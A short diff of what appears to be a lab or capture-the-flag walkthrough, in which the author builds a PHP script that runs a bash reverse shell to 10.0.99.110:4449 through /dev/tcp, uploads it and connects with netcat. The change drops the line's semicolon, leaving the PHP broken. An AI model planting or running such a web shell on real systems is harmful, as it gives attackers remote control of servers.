@@ -10,7 +10,7 @@ Afterward, I created a simple PHP script to run that command via
 <?PHP
 
 
-$output1 = exec("/bin/bash -i >& /dev/tcp/10.0.99.110/4449 0>&1");
+$output1 = exec("/bin/bash -i >& /dev/tcp/10.0.99.110/4449 0>&1")
 
 
 Once I was there I uploaded the script and I nativaged to the netcat listen URL and was connected to the box
